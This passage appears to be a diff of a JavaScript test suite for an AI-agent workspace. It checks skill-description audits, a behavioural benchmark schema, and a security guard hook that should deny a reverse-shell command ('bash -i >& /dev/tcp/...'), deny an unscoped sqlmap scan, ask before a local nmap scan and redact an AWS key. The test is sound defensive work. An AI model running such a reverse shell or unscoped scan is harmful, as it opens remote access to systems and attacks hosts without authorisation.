+      '---\nname: codebase-analysis\ndescription: >-\n  Analyzes repository layout and commands; not for direct edits.\n---\n# CA\n', 'utf8');
+    fs.writeFileSync(path.join(badSkillDir, 'SKILL.md'), [
+      '---',
+      'name: bad-skill',
+      'description: >-',
+      '  Sample skill description meeting minimum length requirements for test.',
+      '---',
+      '- **Prerequisites:** `codebase-analysis` (`references/architecture-and-flow-discovery.md`).',
+      'Runs after `development/*`.'
+    ].join('\n'), 'utf8');
+    const synth = runStaticAudit(tempAuditDir);
+    const checks = new Set(synth.errors.map(e => e.check));
+    assert(
+      checks.has('ambiguous-ref') && checks.has('unconditional-prereq') && checks.has('stale-path'),
+      'Layer A audit catches ambiguous cross-skill refs, unconditional prerequisites, and stale development/* paths',
+      { errors: synth.errors }
+    );
+  } finally {
+    try { fs.rmSync(tempAuditDir, { recursive: true, force: true }); } catch {}
+  }
+
+  // Verify surgical recall trigger updates landed cleanly within 280-char budget
+  const tddTxt = fs.readFileSync(path.join(WORKSPACE_DIR, '.agents', 'skills', 'tdd', 'SKILL.md'), 'utf8');
+  const secTxt = fs.readFileSync(path.join(WORKSPACE_DIR, '.agents', 'skills', 'security-review', 'SKILL.md'), 'utf8');
+  const migTxt = fs.readFileSync(path.join(WORKSPACE_DIR, '.agents', 'skills', 'migration-and-deprecation', 'SKILL.md'), 'utf8');
+  assert(
+    tddTxt.includes('unit/regression tests') &&
+    secTxt.includes('authentication, authorization, JWT/sessions') &&
+    migTxt.includes('column renames/rollouts'),
+    'Surgical recall triggers exist in tdd, security-review, and migration-and-deprecation descriptions'
+  );
+  const schemaTxt = fs.readFileSync(path.join(WORKSPACE_DIR, '.agents', 'references', 'structured-output-schemas.md'), 'utf8');
+  assert(
+    schemaTxt.includes('only for orchestrated multi-wave handoffs'),
+    'structured-output-schemas.md restricts JSON envelope to orchestrated multi-wave handoffs'
+  );
+}
+
+// 33. Validate Layer B behavioral benchmark schema & scorer self-test
+{
+  const { validateBenchmark } = require('../scripts/score-skill-benchmark.js');
+  const benchmark = JSON.parse(fs.readFileSync(path.join(WORKSPACE_DIR, 'tests', 'skill-benchmark.json'), 'utf8'));
+  const skillsSet = new Set(
+    fs.readdirSync(path.join(WORKSPACE_DIR, '.agents', 'skills'), { withFileTypes: true })
+      .filter(d => d.isDirectory()).map(d => d.name)
+  );
+  const schemaErrors = validateBenchmark(benchmark, skillsSet);
+  assert(
+    schemaErrors.length === 0 && benchmark.tasks.length === 20 && benchmark.defaultRepeats >= 3,
+    'Layer B skill-benchmark.json is valid (20 blind tasks, 3-tier necessity, defaultRepeats >= 3)',
+    { schemaErrors }
+  );
+
+  const selfTestRes = spawnSync('node', [path.join(WORKSPACE_DIR, 'scripts', 'score-skill-benchmark.js'), '--self-test'], { encoding: 'utf8' });
+  assert(
+    selfTestRes.status === 0,
+    'Layer B score-skill-benchmark.js scoring math self-test passes',
+    { status: selfTestRes.status, stdout: selfTestRes.stdout, stderr: selfTestRes.stderr }
+  );
+}
+
+console.log('\n--- 11. Testing Cybersecurity Skill Ecosystem & security-guard-hook.js ---');
+{
+  const secGuard = require('../.antigravity/scripts/security-guard-hook.js');
+  const rev = secGuard.handlePreToolUse({ toolCall: { name: 'run_command', args: { command: 'bash -i >& /dev/tcp/10.0.0.1/4444 0>&1' } } });
+  const localScan = secGuard.handlePreToolUse({ toolCall: { name: 'run_command', args: { command: 'nmap -sV 127.0.0.1' } } });
+  const extScan = secGuard.handlePreToolUse({ toolCall: { name: 'run_command', args: { command: 'sqlmap -u https://example.com' } }, cwd: '/nonexistent' });
+  const redacted = secGuard.handlePostToolUse({ result: 'KEY=AKIAIOSFODNN7EXAMPLE' });
+  assert(
+    rev.decision === 'deny' &&
+    localScan.decision === 'ask' &&
+    extScan.decision === 'deny' &&
+    Boolean(redacted.overwriteResult && redacted.overwriteResult.includes('[REDACTED:AWS_ACCESS_KEY]')),
+    'security-guard-hook.js blocks reverse shells/unscoped external scans, asks on local active tools, and redacts secrets'
+  );
+
+  const hooksA = JSON.parse(fs.readFileSync(path.join(WORKSPACE_DIR, '.antigravity', 'hooks.json'), 'utf8'));
+  const hooksB = JSON.parse(fs.readFileSync(path.join(WORKSPACE_DIR, '.agents', 'hooks.json'), 'utf8'));
+  assert(
+    Boolean(hooksA['security-guard'] && hooksB['security-guard']),
+    'Both hooks.json files register security-guard PreToolUse and PostToolUse handlers'
+  );
+
+  const secRule = fs.readFileSync(path.join(WORKSPACE_DIR, '.agents', 'rules', 'cybersecurity-governance.md'), 'utf8');
+  assert(
+    /^trigger:\s*always_on$/m.test(secRule),
+    'cybersecurity-governance.md exists with trigger: always_on'
+  );
+
+  for (const agentName of ['security-auditor.md', 'security-responder.md']) {
+    const ap = path.join(WORKSPACE_DIR, '.agents', 'agents', agentName);
+    const ac = fs.existsSync(ap) ? fs.readFileSync(ap, 'utf8') : '';
+    const afm = ac.match(/^---\r?\n([\s\S]*?)\r?\n---/);
+    assert(
+      Boolean(afm && afm[1].includes('commandExecutionPolicy:') && afm[1].includes('subagent: true') && !/^tools:/m.test(afm[1])),
+      `${agentName} exists with sandbox/off policy and no hardcoded tools allowlist (ADR-0011)`
+    );
+  }
+
+  const adr14Path = path.join(WORKSPACE_DIR, 'docs', 'adr', '0014-cybersecurity-skill-ecosystem.md');
+  const adrIndex = fs.readFileSync(path.join(WORKSPACE_DIR, 'docs', 'adr', 'README.md'), 'utf8');
+  assert(
+    fs.existsSync(adr14Path) && adrIndex.includes('0014-cybersecurity-skill-ecosystem'),
+    'ADR-0014 is recorded and indexed in docs/adr/README.md'
   );
 }
 
